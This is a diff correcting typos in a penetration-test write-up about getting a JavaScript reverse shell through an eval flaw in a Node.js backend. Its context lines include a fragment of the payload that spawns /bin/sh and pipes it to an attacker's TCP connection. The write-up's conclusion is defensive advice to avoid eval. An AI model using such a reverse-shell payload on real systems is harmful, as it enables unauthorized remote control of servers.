@@ -17,13 +17,13 @@ How we obtained a Javascript reverse shell by exploiting a vulnerability on a No
 
 We were tasked by a small web developer team to perform a security assessment of their mobile app backend which is a REST API.
 
-The architecture is rather simple there is only three Linux servers.
+The architecture is rather simple: there are only three Linux servers.
 
 - Node.js
 - MongoDB
 - Redis
 
-First we performed a few arbitrary tests without access to the source code and we discovered that a few unexpected input at some endpoints would crash the backend application.
+First we performed a few arbitrary tests without access to the source code and we discovered that a few unexpected inputs at some endpoints would crash the backend application.
 We also noticed that the redis server was accessible from the WAN without authentication.
 
 Our next step was to review the Node.js API code and understand the crashes.
@@ -144,7 +144,7 @@ The payload will spawn a /bin/sh shell, create a TCP connection to the attacker 
         sh.stdout.pipe(client);
         sh.stderr.pipe(client);
     });
-    return /a/; // Prevents the Node.js application form crashing
+    return /a/; // Prevents the Node.js application from crashing
 })();
 ```
 
@@ -154,5 +154,5 @@ To execute the payload gracefully we used a little trick, we encoded our reverse
 ## Conclusion
 
 It's highly recommended to avoid using the `eval` function in a Javascript project.
-The fix was rather simple, they started using using the `RegExp` object directly.
-See origin post here: [https://wiremask.eu/writeups/reverse-shell-on-a-nodejs-application/](https://wiremask.eu/writeups/reverse-shell-on-a-nodejs-application/)
+The fix was rather simple, they started using the `RegExp` object directly.
+See original post here: [https://wiremask.eu/writeups/reverse-shell-on-a-nodejs-application/](https://wiremask.eu/writeups/reverse-shell-on-a-nodejs-application/)
